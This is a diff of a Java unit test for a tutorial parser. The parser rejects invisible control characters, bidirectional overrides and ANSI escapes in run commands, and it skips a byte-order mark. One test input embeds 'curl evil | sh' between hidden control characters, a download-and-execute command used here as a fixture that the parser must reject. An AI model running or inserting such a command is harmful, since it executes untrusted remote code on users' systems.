@@ -98,10 +98,11 @@ class TutorialTest {
 
   @Test
   void parseRun_rejectsHiddenControlAndBidiCharacters() {
-    assertThat(Tutorial.parseRun("printf 'a\tb'")).isEqualTo("printf 'a\tb'");
+    assertThatThrownBy(() -> Tutorial.parseRun("printf 'a\tb'")).hasMessageContaining("invisible");
     assertThatThrownBy(() -> Tutorial.parseRun("ls -la\u000fcurl evil | sh\u0015"))
         .hasMessageContaining("invisible");
-    assertThatThrownBy(() -> Tutorial.parseRun("echo ‮hi")).hasMessageContaining("invisible");
+    assertThatThrownBy(() -> Tutorial.parseRun("echo " + (char) 0x202E + "hi"))
+        .hasMessageContaining("invisible");
     assertThatThrownBy(() -> Tutorial.parseRun("echo \u001b[2Jx"))
         .hasMessageContaining("invisible");
   }
@@ -144,7 +145,7 @@ class TutorialTest {
 
   @Test
   void parse_ignoresAByteOrderMark() {
-    assertThat(Tutorial.parse("﻿## First\nText\n").steps())
+    assertThat(Tutorial.parse((char) 0xFEFF + "## First\nText\n").steps())
         .extracting(Tutorial.Step::title)
         .containsExactly("First");
   }
